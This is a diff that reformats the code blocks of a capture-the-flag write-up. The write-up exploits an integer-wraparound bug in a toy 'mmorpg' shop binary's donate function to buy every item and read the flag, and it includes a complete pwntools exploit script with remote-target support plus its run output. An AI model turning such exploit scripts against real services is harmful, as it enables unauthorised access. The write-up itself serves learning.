@@ -33,16 +33,15 @@ nowhere. Fortunately there is no stack overflow.
 
 Three menu options: buy, complete purchase, donate. Donate is where it breaks:
 
-<div class="code">
-  <div class="code-cap">main — donate branch</div>
-<pre><code>      printf(<span class="s">"How much do you want to donate?\n&gt; "</span>);
-      __isoc99_scanf(<span class="s">"%d"</span>, &amp;local_128);
+```c title="main — donate branch"
+      printf("How much do you want to donate?\n> ");
+      __isoc99_scanf("%d", &local_128);
       iVar1 = local_128;
-      <span class="k">if</span> (local_128 &lt; <span class="n">0</span>) {
-        iVar1 = <span class="n">0</span>;
+      if (local_128 < 0) {
+        iVar1 = 0;
       }
-      local_12c = local_12c - iVar1;</code></pre>
-</div>
+      local_12c = local_12c - iVar1;
+```
 
 `local_128` is a signed `int` — that is what makes `if (local_128 < 0)` meaningful.
 `local_12c` is a `uint`: the coin balance. The guard only rejects negative values,
@@ -54,16 +53,15 @@ Starting balance is 1000 (`0x3e8`). Donate 1001 and the balance becomes
 
 That alone is not enough, because the shop casts it back:
 
-<div class="code">
-  <div class="code-cap">purchase_equipment — the check that fights back</div>
-<pre><code>  <span class="k">case</span> <span class="n">1</span>:
-    local_14 = <span class="n">400446</span>;
-    <span class="k">if</span> (<span class="n">400445</span> &lt; *param_1) {     <span class="c">// *param_1 is int*, so signed</span>
-      shadow = <span class="n">1</span>;
-      *param_1 = *param_1 + -<span class="n">400446</span>;
+```c title="purchase_equipment — the check that fights back"
+  case 1:
+    local_14 = 400446;
+    if (400445 < *param_1) {     // *param_1 is int*, so signed
+      shadow = 1;
+      *param_1 = *param_1 + -400446;
     }
-    <span class="k">break</span>;</code></pre>
-</div>
+    break;
+```
 
 `param_1` is `int *`, so `0xffffffff` reads as `-1`, and `-1 < 400445`. The cheap
 items are unreachable. The balance has to be wrapped back into the positive signed
@@ -98,13 +96,12 @@ negativity check would have caught.
 
 The flag path is gated on five booleans set by purchases:
 
-<div class="code">
-  <div class="code-cap">main — option 2</div>
-<pre><code>    <span class="k">else if</span> (local_124 == <span class="n">2</span>) {
-      <span class="k">if</span> ((((shadow != <span class="n">0</span>) &amp;&amp; (abyss != <span class="n">0</span>)) &amp;&amp; (dragon != <span class="n">0</span>)) &amp;&amp;
-          ((celestial != <span class="n">0</span> &amp;&amp; (phantom != <span class="n">0</span>)))) {
-        local_120 = fopen(<span class="s">"flag.txt"</span>, <span class="s">"r"</span>);</code></pre>
-</div>
+```c title="main — option 2"
+    else if (local_124 == 2) {
+      if ((((shadow != 0) && (abyss != 0)) && (dragon != 0)) &&
+          ((celestial != 0 && (phantom != 0)))) {
+        local_120 = fopen("flag.txt", "r");
+```
 
 So: donate three times, buy all five items, complete the purchase.
 
@@ -114,97 +111,95 @@ The full script, same as `exploit.py`: it keeps the `start()` helper, so `GDB=1`
 breaks under pwndbg and `REMOTE=1 ./exploit.py <host> <port>` points it at the
 service without edits.
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], sys.argv[<span class="n">2</span>], *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], sys.argv[2], *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./mmorpg'</span>
+'''.format(**locals())
+
+exe = './mmorpg'
 elf = context.binary = ELF(exe, checksec=False)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'debug'</span>
-<!-- -->
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logbase(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<!-- -->
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
-<!-- -->
-<span class="c"># Lib-C library, can use pwninit/patchelf to patch binary</span>
-<span class="c"># libc = ELF("./libc.so.6")</span>
-<span class="c"># ld = ELF("./ld-2.27.so")</span>
-<!-- -->
-offset = <span class="n">72</span>
-<!-- -->
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'debug'
+
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logbase(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
+# Lib-C library, can use pwninit/patchelf to patch binary
+# libc = ELF("./libc.so.6")
+# ld = ELF("./ld-2.27.so")
+
+offset = 72
+
 io = start()
-<!-- -->
-<span class="k">def</span> menu(choice):
-    sla(b<span class="s">'&gt; '</span>, str(choice).encode())
-<!-- -->
-<span class="k">def</span> buy(item):
-    menu(<span class="n">1</span>)
-    sla(b<span class="s">'Choose what you want to buy : '</span>, str(item).encode())
-<!-- -->
-<span class="k">def</span> donate(amount):
-    menu(<span class="n">3</span>)
-    sla(b<span class="s">'&gt; '</span>, str(amount).encode())
-<!-- -->
-<!-- -->
-<span class="c"># 1. Donate to get coins back to positive range</span>
-<span class="c"># Coins start at 1000</span>
-<span class="c"># 1000 - 1001 = 0xffffffff (-1)</span>
-donate(<span class="n">1001</span>)
-<span class="c"># 0xffffffff - 2147483647 = 0x80000000 (-2147483648)</span>
-donate(<span class="n">2147483647</span>)
-<span class="c"># 0x80000000 - 1 = 0x7fffffff (2147483647)</span>
-donate(<span class="n">1</span>)
-<!-- -->
-<!-- -->
-<span class="k">for</span> i <span class="k">in</span> <span class="k">range</span>(<span class="n">1</span>,<span class="n">6</span>):
+
+def menu(choice):
+    sla(b'> ', str(choice).encode())
+
+def buy(item):
+    menu(1)
+    sla(b'Choose what you want to buy : ', str(item).encode())
+
+def donate(amount):
+    menu(3)
+    sla(b'> ', str(amount).encode())
+
+
+# 1. Donate to get coins back to positive range
+# Coins start at 1000
+# 1000 - 1001 = 0xffffffff (-1)
+donate(1001)
+# 0xffffffff - 2147483647 = 0x80000000 (-2147483648)
+donate(2147483647)
+# 0x80000000 - 1 = 0x7fffffff (2147483647)
+donate(1)
+
+
+for i in range(1,6):
     buy(i)
-<!-- -->
-menu(<span class="n">2</span>)
-<!-- -->
+
+menu(2)
+
 io.interactive()
-<span class="c">#RE:CTF{iwant_sukiya_so_badd_____________chere_my_qrcode!!}</span></code></pre>
-</div>
+#RE:CTF{iwant_sukiya_so_badd_____________chere_my_qrcode!!}
+```
 
 `offset = 72` is leftover from the stack-overflow template and goes unused — the
 exploit never writes past a buffer, it just asks the shop for five items. Running
 it locally shows the balance walk, which is the whole exploit in one column:
 
-<div class="code">
-  <div class="code-cap">$ python3 exploit.py</div>
-<pre><code>Your coins : <span class="n">1000</span>          <span class="c"># starting balance</span>
-Your coins : <span class="n">-1</span>            <span class="c"># donated 1001  -&gt; 0xffffffff</span>
-Your coins : <span class="n">-2147483648</span>   <span class="c"># donated INT_MAX -&gt; 0x80000000</span>
-Your coins : <span class="n">2147483647</span>    <span class="c"># donated 1     -&gt; 0x7fffffff</span>
-Your coins : <span class="n">2147083201</span>    <span class="c"># after Shadowweave Plate</span>
-Your coins : <span class="n">2147081551</span>    <span class="c"># after Abyssal Guardian Set</span>
-Your coins : <span class="n">2147061101</span>    <span class="c"># after Dragonlord's Regalia</span>
-Your coins : <span class="n">2147018254</span>    <span class="c"># after Celestial Light Armor</span>
-Your coins : <span class="n">2147017304</span>    <span class="c"># after Phantom Veil Cloak</span>
-Here is your flag : <span class="s">fake_flag{test_test}</span></code></pre>
-</div>
+```text title="$ python3 exploit.py"
+Your coins : 1000          # starting balance
+Your coins : -1            # donated 1001  -> 0xffffffff
+Your coins : -2147483648   # donated INT_MAX -> 0x80000000
+Your coins : 2147483647    # donated 1     -> 0x7fffffff
+Your coins : 2147083201    # after Shadowweave Plate
+Your coins : 2147081551    # after Abyssal Guardian Set
+Your coins : 2147061101    # after Dragonlord's Regalia
+Your coins : 2147018254    # after Celestial Light Armor
+Your coins : 2147017304    # after Phantom Veil Cloak
+Here is your flag : fake_flag{test_test}
+```
 
 `printf("Your coins : %d\n", (ulong)local_12c)` is the reason the display flips to
 negative: the unsigned balance is printed through `%d`, so the moment the value
